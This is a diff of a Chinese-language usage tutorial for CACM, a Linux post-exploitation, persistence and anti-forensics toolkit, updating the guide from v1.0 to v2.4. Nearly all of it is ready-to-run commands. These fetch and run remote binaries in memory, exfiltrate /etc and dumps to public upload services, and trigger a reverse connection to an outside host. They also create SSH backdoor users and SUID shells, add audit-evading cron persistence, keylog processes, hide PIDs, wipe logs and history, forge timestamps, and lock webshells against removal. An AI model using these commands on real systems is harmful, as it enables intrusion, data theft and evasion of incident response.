@@ -1,468 +1,388 @@
-# CACM 工具使用教程
+# CACM 工具使用教程（v2.4）
 
-> 基于当前代码 `commands/` 目录的真实命令实现整理。
-> 项目地址: https://github.com/RuoJi6/CACM
+> Come and catch me · Linux 后渗透 / 权限维持 / 反取证一体化工具集  
+> 本教程覆盖 v2.4 全部 **43** 个命令模块。完整速查见 [速查表](./CACM-工具速查表---CACM-Tools-Reference-Table)。
 
----
+## 目录
 
-## 📖 简介
-
-**CACM (Come and catch me)** 是一款 Go 编写的 Linux **后渗透 / 权限维持 / 反取证** 工具集。当前版本（`v1.0`）共集成 **37** 个命令模块，涵盖：
-
-- 信息收集（端口扫描、子域名、密钥/凭证扫描、EDR 识别、Java/Docker 信息）
-- 网络隐蔽（Ghost IP、端口复用、TCP 转发、隐蔽下载/上传）
-- 远程访问与传输（静默 SSH/SCP）
-- 权限提升与维持（SUID Shell、SSH 后门用户、用户切换）
-- 隐蔽 & 反取证（进程隐藏、隐藏 HOME / tmux、时间戳修纂、日志清理、安全删除）
-- 数据采集（进程 I/O 嗅探、SSH 流量监控）
-- 代码执行（内存执行）
-
-工具特点：
-
-- 单文件二进制（Go 静态编译），适合上传到目标主机离线运行
-- 内置中英文双语（构建标签切换），ATT&CK 战术映射明确
-- 支持交互式 Shell 与单命令两种使用模式
-- 资源（指纹库、配置）压缩内嵌，UPX 压缩兼容
+- [快速开始](#快速开始)
+- [全局选项](#全局选项)
+- [信息收集](#-信息收集)
+- [网络隐蔽](#-网络隐蔽)
+- [远程访问](#-远程访问)
+- [权限维持](#-权限维持)
+- [权限提升](#-权限提升)
+- [隐蔽与反取证](#-隐蔽与反取证)
+- [代码执行](#-代码执行)
+- [数据采集](#-数据采集)
+- [密码学](#-密码学)
+- [工具下载](#-工具下载)
+- [常用别名](#-常用别名)
+- [v2.4 新功能详解](#-v24-新功能详解)
+- [合法使用声明](#-合法使用声明)
 
 ---
 
-## 🚀 快速开始
-
-### 启动方式
+## 快速开始
 
 ```bash
-# 1. 交互式模式（推荐）
+# 启动交互式 Shell
 ./CACM
-# 输入 xhelp 查看所有可用命令
-CACM> xhelp
 
-# 2. 单命令执行
-./CACM -c "scan 192.168.1.0/24 -p 22,80,443"
+# 单命令模式
+./CACM -c "scan 10.0.0.0/24 -p 1-65535"
 
-# 3. 显示总帮助
+# 全局禁色（管道/重定向友好）
+./CACM --no-color -c "searchall /etc"
+
+# 查看所有命令
 ./CACM -h
+
+# 查看某命令帮助
+./CACM -c "scan -h"
 ```
 
-### 命令通用约定
+## 全局选项
 
-- 所有命令支持 `--help` / `-h` 查看自身参数
-- 大量命令支持 `-o <file>` 输出结果到文件
-- 涉及网络下载的命令通常支持 `--unsafe` 跳过 SSL 验证
+| 选项 | 说明 |
+|---|---|
+| `-c <command>` | 执行单个命令而不进交互 Shell |
+| `-h`, `--help` | 帮助 |
+| `--no-color` | 全局禁色（v2.4 新增） |
 
 ---
 
-## 🛠️ 命令分类详解
+## 🔍 信息收集
 
-按照 ATT&CK 战术与实际用途分组，每个命令包含：功能 · 主要参数 · 典型用法。
-
----
-
-### 一、信息收集 / Reconnaissance
-
-#### 🔹 `scan` — 端口扫描与服务指纹（T1046）
-
-基于 gogo 的高性能扫描，支持自动线程优化、服务/中间件指纹识别。
-
+### `scan` — 端口扫描 + 服务/指纹识别 [T1046]
+基于 gogo 引擎的高性能扫描器。
 ```bash
-scan 192.168.1.0/24 -p 22,80,443      # 子网扫描指定端口
-scan example.com -p 1-65535 -t 4000   # 全端口高并发扫描
-scan 10.0.0.1 --timeout 5000          # 调高连接超时
+scan 10.0.0.0/24 -p 1-65535 -t 4000          # 全端口扫描，4000 线程
+scan 192.168.1.1 -p top1000 --plugins all    # 启用所有插件
 ```
 
-#### 🔹 `netspy` — 主机存活与 ARP 扫描（T1018）
-
+### `netspy` — 内网网段探测（ICMP/ARP/TCP/UDP）[T1018]
 ```bash
-netspy ping 192.168.1.1
-netspy arp  192.168.1.0/24
-netspy scan 10.0.0.0/24
+netspy scan 192.168.1.0/24                   # 自动选择最佳协议
+netspy scan 10.0.0.0/16 --proto arp          # 指定 ARP
 ```
 
-#### 🔹 `dns` — 并发 DNS 解析（T1590.005）
-
+### `dns` / `rdns` — DNS 与反向 DNS [T1590.005]
 ```bash
-dns google.com github.com baidu.com
+dns google.com github.com                    # 并发解析多域名
+rdns 8.8.8.8 1.1.1.1                         # 多公共数据库反查
 ```
 
-#### 🔹 `rdns` — 多源反向 DNS（T1590.005）
-
+### `sub` / `find_subdomains` — 子域枚举 [T1590.005] / [T1083]
 ```bash
-rdns 8.8.8.8 1.1.1.1 4.4.4.4
+sub example.com                              # 通过 crt.sh / ip.thc 枚举
+find_subdomains target.com /var/log          # 在文件中提取
 ```
 
-#### 🔹 `sub` — 公开数据库子域枚举（T1590.005）
-
-通过 crt.sh、ip.thc.org 等公开来源批量枚举子域。
-
+### `ws` — WhatServer 主机/服务器信息 [T1082]
 ```bash
-sub example.com
+ws 10.0.0.1:8080
 ```
 
-#### 🔹 `find_subdomains` — 文件中提取子域（T1083）
-
-```bash
-find_subdomains target.com                # 当前目录
-find_subdomains target.com /var/log /tmp  # 指定多目录
-```
-
-#### 🔹 `ws` — 服务器/主机信息收集（T1082）
-
-```bash
-ws https://example.com
-ws 192.168.1.1:8080
-```
-
-#### 🔹 `xpty` — 已登录用户/终端发现（T1033）
-
+### `xpty` — 列出所有 PTY / 登录用户 [T1033]
 ```bash
 xpty
 ```
 
-#### 🔹 `wfind` — 可写目录发现（T1083）
-
+### `wfind` — 查找可写目录 [T1083]
 ```bash
-wfind /var/www
-wfind /tmp /var/tmp /home
+wfind /var/www /home /tmp
 ```
 
-#### 🔹 `np` — 中文友好的密钥扫描（T1552.001）
-
-支持密码、API Key、Token 等正则匹配，输出可读性高。
-
+### `np` — 中文友好的密钥/凭证扫描 [T1552.001]
 ```bash
-np /tmp
-np /home/user --force
-np /var/www -o secrets.txt
+np /var/www -o leak.txt                      # 试试 |less -R
 ```
 
-#### 🔹 `searchall` — 全局秘密扫描（T1552.001）
-
-可扫描文件系统及环境变量，支持自定义正则。
-
+### `searchall` — 全局秘密搜索 [T1552.001]
 ```bash
-searchall /home
-searchall / --workers 8 --env
-searchall /var/www --custom-regex "password.*=.*" -o leak.txt
+searchall / --workers 8 --env                          # 全盘 + 环境变量
+searchall /home --suffix .php,.py,.go                  # 仅指定后缀
+searchall /home --exclude-ext .log,.bak,.tmp           # 排除指定后缀（v2.4 新增）
+searchall /etc --pattern 'API_[A-Z_]+=.*'              # 自定义正则
+```
+**v2.4 优先级**：`--exclude-ext` 黑名单 > `--suffix` / `--extensions` 白名单（与 rsync/find/gitignore 一致）。
+
+### `lpe` — 内存运行 linPEAS / winPEAS [T1068]
+```bash
+lpe --unsafe --timeout=30                    # 不落盘
 ```
 
-#### 🔹 `lpe` — 内存运行 linPEAS / winPEAS（T1068）
-
+### `edr` — EDR / AV / 防火墙检测 [T1518.001]
 ```bash
-lpe                                # 默认在内存中执行
-lpe --download-only                # 仅下载
-lpe -u https://custom/linpeas.sh --unsafe --timeout=30
+edr scan -v -o edr.txt
 ```
 
-#### 🔹 `edr` — EDR/AV/防火墙识别（T1518.001）
-
+### `jarspy` — Java 进程发现 + JAR 分析 [T1592.002]
 ```bash
-edr scan
-edr scan -v
-edr check -o edr_result.txt
+jarspy --list -o /tmp/jars                   # 列出并提取所有 JAR
+jarspy --decompile /tmp/jars/app.jar         # 反编译
+jarspy heapdump 1234 -o heap.hprof           # 堆转储
 ```
 
-#### 🔹 `jarspy` — Java 进程 / JAR 分析（T1592.002）
-
-```bash
-jarspy --list                      # 仅列出 Java 进程
-jarspy --list -o /tmp/jars         # 列出并提取 JAR
-jarspy --jps                       # 类 jps 模式
-jarspy --heapdump heap.hprof       # 导出堆转储
-jarspy --decompile                 # 反编译 JAR
-```
-
-#### 🔹 `xdocker` — Docker 容器发现/提取（T1613）
-
+### `xdocker` — Docker 容器/镜像发现与文件提取 [T1613]
 ```bash
 xdocker list
-xdocker images
-xdocker search password
-xdocker extract <container_id> /etc/passwd
+xdocker search password                      # 容器内文件搜索
+xdocker copy <id> /etc/shadow ./shadow
+```
+
+### `hgrep` — 人性化 grep（高亮输出）[T1083]
+```bash
+hgrep password /etc /home
 ```
 
 ---
 
-### 二、网络隐蔽 / Network Stealth
+## 🌐 网络隐蔽
 
-#### 🔹 `xghostip` — Ghost IP 虚拟 IP（T1090.003）
-
-通过 `iptables` + 虚拟接口构造源 IP 伪装，需 root。
-
+### `xghostip` — Ghost IP（虚拟 IP + iptables）[T1090.003]
 ```bash
-GHOST_IP=192.168.1.100 xghostip start
+GHOST_IP=10.0.0.99 xghostip start
+GHOST_NAME=kworker xghostip start            # 进程名伪装
 xghostip stop
 ```
 
-| 环境变量 | 说明 |
-|---|---|
-| `GHOST_IP` / `GHOST_IP_WAN` / `GHOST_IP_LAN` | 伪装 IP |
-| `GHOST_NAME` | 进程名伪装 |
-| `GHOST_IPT` | iptables 二进制路径 |
-
-#### 🔹 `xbounce` — TCP 转发/代理（T1090.001）
-
+### `xbounce` — TCP 端口转发 [T1090.001]
 ```bash
-xbounce 8888 192.168.1.100 22   # 本地 8888 → 远程 22
-xbounce list
-xbounce stop 8888
+xbounce 8888 10.0.0.5 22                     # 本机 8888 → 目标 22
 ```
 
-#### 🔹 `portmux` — 端口复用（T1090.001）
-
-在合法端口（如 80）上设置触发器，匹配特定流量后转发到隐蔽后端。
-
+### `portmux` — 端口复用（合法端口触发后门）[T1090.001]
 ```bash
-portmux setup 80 192.168.1.100 4444 "USER-AGENT: backdoor"
-portmux activate 80 "trigger_pattern"
-portmux status
-portmux cleanup
+portmux setup 80 1.2.3.4 4444 "X-CMD"        # 在 80 上检测特定头部触发反连
+portmux clean
 ```
 
-#### 🔹 `dl` — 多方式下载（T1071.001）
-
+### `dl` — 多方式 URL 下载（含 GitHub 代理）[T1071.001]
 ```bash
-dl https://example.com/f.zip
-dl https://raw.githubusercontent.com/... -g           # 走 GitHub 代理
-dl https://example.com/x.sh --unsafe -o x.sh
-dl https://example.com/f --method=python
+dl https://x.com/f -g -o f                   # -g 启用 GitHub 加速
+dl https://x.com/f --method openssl          # 强制使用 openssl
 ```
 
-#### 🔹 `transfer` — 文件上传外泄（T1041）
-
+### `transfer` — 上传到分享服务 [T1041]
 ```bash
-transfer /tmp/data.tar.gz
-transfer /var/www --name exfil.tar
-transfer /tmp/secret.txt --provider bashupload --unsafe
+transfer dump.tar.gz --provider bashupload
+transfer /etc --provider 0x0                 # 自动 tar
 ```
 
 ---
 
-### 三、远程访问 / Remote Access
+## 🔁 远程访问
 
-#### 🔹 `xssh` — 静默 SSH（T1021.004）
-
-跳过 `known_hosts` 校验、复用 ControlMaster、避免在远端留下登录痕迹。
-
+### `xssh` — 静默 SSH（跳过 known_hosts、ControlMaster 复用）[T1021.004]
 ```bash
-xssh user@example.com
-xssh root@10.0.0.1 'whoami; id'
-xssh -p 2222 admin@target.com
+xssh user@host 'id'
+xssh -i key.pem user@host                    # 复用同一通道，不留多次记录
 ```
 
-#### 🔹 `xscp` — 静默 SCP（T1021.004）
-
+### `xscp` — 静默 SCP [T1021.004]
 ```bash
-xscp /tmp/file user@10.0.0.1:/tmp/
-xscp user@remote:/etc/passwd /tmp/passwd
+xscp /tmp/x user@h:/tmp/
 ```
 
 ---
 
-### 四、权限提升 / Privilege Escalation
+## 🛡️ 权限维持
 
-#### 🔹 `xsu` — 静默用户切换（T1134.001，需 root）
-
-无 `wtmp`/`utmp`/`lastlog` 痕迹，避免传统审计。
-
+### `xcron` — 计划任务持久化（systemd timer + crontab 双后端）🆕 [T1053.003]
+v2.4 新增。自动选择最佳后端，支持随机时间扰动、单元名伪装。
 ```bash
-xsu root
+xcron add /tmp/.r --random 30m                       # 默认 systemd timer，30m 内随机抖动
+xcron add /tmp/.r --random 30m --bypass-crontab      # 仅 systemd（不写 crontab，更隐蔽）
+xcron list
+xcron remove 1                                       # 按编号删除
+xcron remove 1,3,5                                   # 批量删除
+```
+
+### `ssh_backdoor` — SSH 后门用户全生命周期 [T1136.001]
+```bash
+ssh_backdoor add bk pass123                  # 添加用户
+ssh_backdoor key bk ~/.ssh/id_rsa.pub        # 注入公钥
+ssh_backdoor hide bk                         # 从 who/last 中隐藏
+ssh_backdoor protect bk                      # immutable 保护配置
+ssh_backdoor del bk                          # 清理
+```
+
+### `suidshell` — SUID Shell 后门 [T1548.001]
+```bash
+suidshell create --path=/tmp/.s --immutable
+suidshell delete --path=/tmp/.s
+```
+
+---
+
+## 👤 权限提升
+
+### `xsu` — 静默切换用户（无 wtmp/utmp 记录）[T1134.001]
+```bash
 xsu mysql /bin/bash
-xsu nobody whoami
+xsu redis 'cat /etc/shadow'
 ```
 
-#### 🔹 `suidshell` — SUID Shell 后门（T1548.001，需 root）
-
-```bash
-suidshell create                                        # 创建默认 SUID Shell
-suidshell create --path=/tmp/.sx --immutable            # 不可删除
-suidshell create --path=/tmp/.sx --reference=/bin/ls --no-time  # 借用时间戳
-suidshell delete --path=/tmp/.sx
-```
-
-#### 🔹 `lpe` — 自动化提权检测
-
-参见上文「信息收集」章节。
+（`lpe` / `suidshell` 见前文。）
 
 ---
 
-### 五、权限维持 / Persistence
+## 🕵️ 隐蔽与反取证
 
-#### 🔹 `ssh_backdoor` — SSH 后门用户（T1136.001，需 root）
-
+### `hide` — 进程隐藏（基于 /proc bind mount）[T1055]
 ```bash
-ssh_backdoor add backup pass123                    # 添加用户
-ssh_backdoor key backup "ssh-rsa AAAAB3NzaC..."    # 写入公钥
-ssh_backdoor hide backup                           # 隐藏账户
-ssh_backdoor protect                               # 防修改保护
-ssh_backdoor list
-ssh_backdoor remove backup
-ssh_backdoor service start                         # 管理 sshd
+hide 1234                                    # 隐藏 PID
+hide list                                    # 列出已隐藏
+hide unhide 1234
 ```
 
----
-
-### 六、隐蔽 & 反取证 / Stealth & Anti-Forensics
-
-#### 🔹 `hide` — 进程隐藏（T1055，需 root）
-
-通过 `bind mount` 覆盖 `/proc/<pid>` 实现 ps/top 不可见。
-
+### `xhome` — 隐蔽临时 HOME 目录 [T1564.001]
 ```bash
-hide 12345
-hide list                # 当前隐藏列表
-hide unhide 12345
-hide unhide 11,22,33     # 批量恢复
-hide unhide-all
-hide cleanup
+xhome create --path=/tmp/.h
+xhome enter                                  # 进入隔离环境
 ```
 
-#### 🔹 `xhome` — 隐藏 HOME（T1564.001）
-
-为攻击者创建独立的隐藏 HOME 工作目录，避免污染目标用户家目录。
-
+### `xtmux` — 隐藏 tmux 会话 [T1564.001]
 ```bash
-xhome create
-xhome create --path=/tmp/.workspace
-xhome status
-xhome cd
-xhome destroy
+xtmux new -d -s hidden                       # 不在 list-sessions 显示
+xtmux attach hidden
 ```
 
-#### 🔹 `xtmux` — 隐藏 tmux 会话（T1564.001）
-
+### `xlock` — 通用文件/目录加锁（chattr 包装）🆕 [T1222.002]
+v2.4 新增。反应急响应：锁后即使 root 也无法删除/修改。
 ```bash
-xtmux new-session -d -s hidden
-xtmux attach -t hidden
-xtmux list-sessions
+xlock /etc/passwd                            # 默认 chattr +i
+xlock /var/log --recursive                   # 递归
+xlock unlock /etc/passwd
+xlock list                                   # 已锁列表
 ```
 
-#### 🔹 `ctime` — 同步 ctime 到 mtime（T1070.006，需 root）
-
+### `ctime` / `notime` / `notime_cp` — 时间戳修纂 [T1070.006]
 ```bash
-ctime /tmp/a.txt
-ctime /tmp/a.txt /tmp/b.txt
+ctime /tmp/a.txt                                     # ctime ← mtime
+notime /etc/passwd touch /tmp/a                      # 以 /etc/passwd 的 mtime 创建
+notime_cp /etc/passwd /tmp/p                         # 完整保留 a/m/c-time
 ```
 
-#### 🔹 `notime` — 借用时间戳执行命令（T1070.006，需 root）
-
-以参考文件的时间戳为「当前时间」执行命令。
-
-```bash
-notime /etc/passwd touch /tmp/newfile
-notime /usr/bin/bash cp /tmp/x /usr/bin/
-```
-
-#### 🔹 `notime_cp` — 时间戳保留复制（T1070.006）
-
-```bash
-notime_cp /etc/passwd /tmp/passwd.bak
-notime_cp /original/dir /new/dir
-```
-
-#### 🔹 `shred` — 安全删除（T1070.004）
-
+### `shred` — 随机覆写后删除 [T1070.004]
 ```bash
 shred /tmp/x.log
-shred /tmp/a /tmp/b /tmp/c
 ```
 
-#### 🔹 `xlog` — 日志行删除 / journal 清理（T1070.003，需 root）
-
+### `xlog` — 日志清理 [T1070.003]
 ```bash
-xlog "admin login"  /var/log/auth.log
-xlog "curl"         /home/user/.bash_history
-xlog --journal --since="2024-01-01"
+xlog "192.168.1.99" /var/log/auth.log        # 删除含 IP 的行
+xlog --journal "ssh"                         # 清理 systemd journal
 ```
 
-#### 🔹 `historydel` — Shell 历史清理（T1070.003）
-
+### `historydel` — Shell 历史管理 [T1070.003]
 ```bash
-historydel list                  # 列出
-historydel search "curl" root    # 搜索某用户的历史
-historydel delrange 10 20        # 删除指定行范围
-historydel clear                 # 清空所有历史
+historydel list
+historydel search 'wget'
+historydel delrange 10 20                    # 删除第 10-20 条
 ```
 
 ---
 
-### 七、代码执行 / Execution
+## 🧬 代码执行
 
-#### 🔹 `memexec` — 内存执行（T1055）
-
-无落盘运行，可从 URL/stdin 读取并直接在内存执行。
-
+### `memexec` — 内存加载执行 [T1055]
 ```bash
-memexec /tmp/payload arg1 arg2
-memexec https://example.com/elf
-curl -s https://example.com/elf | memexec
+memexec /tmp/elf arg1 arg2                   # 路径
+memexec https://x.com/elf arg                # URL（直接拉取）
+cat elf | memexec - arg                      # stdin
 ```
 
 ---
 
-### 八、数据采集 & 监控 / Data Collection
+## 📡 数据采集
 
-#### 🔹 `tit` — 进程 I/O 嗅探（T1056.001，需 root）
-
+### `tit` — 进程 stdin/stdout 嗅探（键盘记录）[T1056.001]
 ```bash
-tit list                  # 列出可监听的目标进程
-tit 12345 30              # 监听 PID 12345，30 秒
-tit 12345 60 --debug
+tit 12345 30                                 # 监听 PID 30 秒
 ```
 
-#### 🔹 `sshmon` — SSH 监控（T1040）
-
-监听 SSH 会话/网络流量，可加密、隐蔽、限大小。
-
+### `sshmon` — SSH 流量监控/嗅探 [T1040]
 ```bash
-sshmon start
-sshmon start --size=100 --encrypt --stealth
-sshmon logs --tail=50
-sshmon status
+sshmon start --encrypt                       # 加密保存
 sshmon stop
-sshmon clean
+sshmon dump --decrypt
 ```
 
 ---
 
-## 🔧 环境变量 / Environment Variables
+## 🔐 密码学
+
+### `enc` / `dec` — AES-256-GCM 加密/解密 [T1027]
+密钥来自环境变量 `HS_TOKEN`。
+```bash
+HS_TOKEN=mysecret enc plain.txt out.enc
+HS_TOKEN=mysecret dec out.enc plain.txt
+echo "data" | HS_TOKEN=k enc - -             # 走 stdin/stdout
+```
+
+---
+
+## 📥 工具下载
+
+### `bin` — 静态二进制下载器 [T1105]
+v2.4 新增 `P1soda v0.0.6`（Webshell 管理）与 `qscan v1.8.1`（资产扫描），三架构齐全。
+```bash
+bin list                                     # 查看所有可用工具
+bin get qscan                                # 自动识别架构下载
+bin get P1soda --arch linux/arm64
+```
+
+---
+
+## 🧰 常用别名 (`common`)
 
 ```bash
-# 加密密钥（部分内部加解密功能使用）
-export HS_TOKEN="your_secret_key_here"
-
-# CACM 工作目录
-export CACM_HOME="/tmp/.cacm_workspace"
-
-# Ghost IP
-export GHOST_IP=192.168.1.100
-export GHOST_NAME=kworker/u2:1
+ll        # ls -la
+lt        # ls -lat（按时间排序）
+ltr       # ls -latr
+lss       # ls -lS（按大小）
+lssr      # ls -lSr
+psg X     # ps -ef | grep X | grep -v grep
+lsg X     # ls | grep X
 ```
 
 ---
 
-## 🔐 权限要求摘要
+## 🆕 v2.4 新功能详解
 
-| 类别 | 命令 |
-|---|---|
-| 必须 root | `ctime` `notime` `xghostip` `hide` `xlog` `portmux` `xbounce` `ssh_backdoor` `suidshell` `tit` `xsu` |
-| Docker 组或 root | `xdocker` |
-| 普通用户即可 | 其余命令 |
+### 1. `xcron` 计划任务持久化
+- **双后端**：自动选择 systemd timer（优先）或 crontab。
+- **随机扰动**：`--random 30m` 每次执行时间在窗口内随机化，规避 IDS 时序。
+- **`--bypass-crontab`**：不写入 crontab，仅 systemd 后端，逃避 `crontab -l` 审计。
+- **批量管理**：`xcron remove 1,3,5` 按列表编号删除。
+
+### 2. `xlock` 文件加锁
+- **chattr 包装**：默认 `+i` immutable，可叠加 `+a` append-only。
+- **递归**：`--recursive` 整目录加锁。
+- **白名单豁免**：通过 xattr 标记可信文件不锁。
+- **反应急响应**：典型场景——给 webshell / 后门加锁，即使 root 也需先 `chattr -i` 才能删。
+
+### 3. `searchall --exclude-ext` 排除后缀
+- **优先级最高**：黑名单先生效，覆盖任何白名单（与 rsync/find/gitignore 一致）。
+- **多形式**：`--exclude-ext` / `--exclude-extensions` / `-xe`，支持 `=value` 形式。
+- **逗号分隔**：`.log,.bak,.tmp` 或 `log,bak,tmp` 都接受。
+
+### 4. `bin` 模块新工具
+- **P1soda v0.0.6**：Webshell 管理工具。
+- **qscan v1.8.1**：高性能资产扫描器。
+- 三架构：linux/amd64、linux/arm64、windows/amd64。
+
+### 5. `--no-color` 全局开关
+所有命令的 ANSI 染色一键关闭，便于 `| grep` / `| less` / 重定向到日志文件。
+
+### 6. SIGINT 修复
+Ctrl+C 中断不再残留输出/僵尸进程，所有长跑命令都会优雅退出。
 
 ---
 
 ## ⚠️ 合法使用声明
 
-- 仅限**授权**渗透测试与安全研究
-- 使用前必须取得目标系统**书面授权**
-- 严格遵守当地法律法规，不得用于任何非法活动
-- 工具作者与维护者**不对滥用承担任何责任**
-
----
-
-## 🔗 相关链接
-
-- 项目主页: https://github.com/RuoJi6/CACM
-- 速查表: [CACM 工具速查表](./CACM-工具速查表---CACM-Tools-Reference-Table)
-- English: [CACM Tool Usage Guide](./CACM-Tool-Usage-Guide)
-
----
-*CACM (Come and catch me) – Linux 后渗透 / 权限维持 / 反取证工具集 v1.0*
+本工具仅供**授权范围内的安全研究与渗透测试**使用，使用前必须取得目标系统书面授权，并遵守所在地法律法规。任何未授权使用造成的后果由使用者本人承担。
